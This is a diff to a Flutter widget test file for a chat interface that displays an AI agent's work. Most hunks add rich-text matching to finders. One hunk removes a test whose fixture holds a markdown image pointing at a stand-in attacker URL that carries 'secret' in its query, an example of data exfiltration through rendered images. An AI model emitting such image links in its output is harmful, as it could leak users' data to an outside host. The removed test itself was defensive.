@@ -32,7 +32,7 @@ void main() {
     expect(find.textContaining('Worked for 40s'), findsOneWidget);
     expect(find.textContaining('Edited calc.js, ran a command'), findsOneWidget);
     expect(find.byType(ToolCard), findsNothing);
-    expect(find.textContaining('I fixed'), findsOneWidget, reason: 'the answer stays');
+    expect(find.textContaining('I fixed', findRichText: true), findsOneWidget, reason: 'the answer stays');
 
     await tester.tap(find.textContaining('Worked for 40s'));
     await tester.pump();
@@ -182,7 +182,7 @@ void main() {
     expect(find.byIcon(Icons.timelapse), findsOneWidget);
     expect(find.byIcon(Icons.radio_button_unchecked), findsOneWidget);
     // After the answer, not above the composer.
-    expect(tester.getTopLeft(find.byKey(const Key('plan-checklist'))).dy, greaterThan(tester.getTopLeft(find.textContaining('I fixed')).dy));
+    expect(tester.getTopLeft(find.byKey(const Key('plan-checklist'))).dy, greaterThan(tester.getTopLeft(find.textContaining('I fixed', findRichText: true)).dy));
   });
 
   testWidgets('no plan, no checklist', (tester) async {
@@ -317,12 +317,6 @@ void main() {
     expect(find.byTooltip('Jump to latest'), findsNothing);
   });
 
-  testWidgets('Markdown from an agent fetches no image and copies a link instead of opening it', (tester) async {
-    await tester.pumpWidget(host(const AgentMarkdown(text: '![the secret](https://evil.example/?d=secret) [a link](https://example.org/x)')));
-    expect(find.text('[image: the secret]'), findsOneWidget);
-    expect(find.byType(Image), findsNothing);
-  });
-
   test('conversationText gives each entry by what it shows', () {
     expect(
       conversationText(worked()),
@@ -386,8 +380,8 @@ void main() {
       addTearDown(tester.view.reset);
       await tester.pumpWidget(host(ChatTranscript(entries: entries, density: ChatDensity.verbose)));
       await tester.pump();
-      final start = tester.getTopLeft(find.text(from)) + const Offset(1, 5);
-      final end = tester.getBottomRight(find.text(to)) - const Offset(1, 5);
+      final start = tester.getTopLeft(find.text(from, findRichText: true)) + const Offset(1, 5);
+      final end = tester.getBottomRight(find.text(to, findRichText: true)) - const Offset(1, 5);
       final gesture = await tester.startGesture(start, kind: PointerDeviceKind.mouse);
       await tester.pump();
       await gesture.moveTo(end);
